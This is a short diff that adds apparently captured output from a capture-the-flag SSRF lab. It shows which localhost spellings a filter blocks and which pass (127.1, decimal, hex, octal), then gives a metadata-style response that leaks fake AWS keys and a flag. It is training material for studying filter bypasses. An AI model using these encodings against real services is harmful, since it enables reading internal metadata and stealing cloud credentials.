@@ -1,0 +1,11 @@
+127.0.0.1      -> 400
+localhost      -> 400
+127.1          -> 200
+2130706433     -> 200
+0x7f000001     -> 200
+017700000001   -> 200
+{"preview":"hostname\niam/\n","status":200}
+
+{"preview":"{\"AccessKeyId\":\"AKIA-LAB-FAKE\",\"SecretAccessKey\":\"FLAG{127_dot_1_is_still_localhost}\"}\n","status":200}
+
+[+] FLAG: FLAG{127_dot_1_is_still_localhost}
